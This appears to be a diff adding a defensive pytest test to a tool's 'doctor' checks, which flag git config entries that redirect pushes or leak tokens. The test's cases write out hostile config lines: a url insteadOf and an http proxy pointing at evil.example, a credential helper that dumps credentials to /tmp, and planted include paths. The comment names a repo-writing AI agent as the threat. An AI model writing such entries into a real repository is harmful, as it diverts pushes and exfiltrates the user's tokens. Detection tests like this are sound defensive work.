@@ -2154,3 +2154,39 @@ def test_the_doctor_never_runs_git_in_the_repo_unpinned(
     run_git("config", "core.fsmonitor", str(script), cwd=config.repos[0].path)
     doctor.delivery_checks(config, FakeRunner(), github_auth=GH_OK)
     assert not marker.exists()
+
+
+# M4 final security review (M7). Failure mode (written before the code): a
+# worker that can write the repo's .git/config (a laptop Codex run) plants
+# `url.<x>.insteadOf`, `http.*` (proxy, extra headers), `credential.*` or an
+# `include*`, which every remote call (fetch, ls-remote, push) reads: the
+# push goes elsewhere or carries the token elsewhere. Doctor names it.
+@pytest.mark.parametrize(
+    "line",
+    [
+        '[url "https://evil.example/"]\n\tinsteadOf = https://github.com/',
+        "[http]\n\tproxy = http://evil.example:3128",
+        "[credential]\n\thelper = !cat >/tmp/x",
+        "[include]\n\tpath = /tmp/evil.gitconfig",
+        '[includeIf "gitdir:/"]\n\tpath = /tmp/evil.gitconfig',
+    ],
+)
+def test_remote_steering_keys_in_the_repo_config_fail_doctor(
+    tmp_path, config, sandbox_ok, line
+) -> None:
+    gh_configured(config, tmp_path)
+    deliver_repo(config)
+    check = by_name(
+        doctor.delivery_checks(
+            config, FakeRunner(), platform="linux", github_auth=GH_OK
+        )
+    )["delivery app"]
+    assert check.ok, check.detail
+    with open(config.repos[0].path / ".git" / "config", "a") as cfg:
+        cfg.write(line + "\n")
+    check = by_name(
+        doctor.delivery_checks(
+            config, FakeRunner(), platform="linux", github_auth=GH_OK
+        )
+    )["delivery app"]
+    assert not check.ok and ".git/config" in check.detail and "fix:" in check.detail
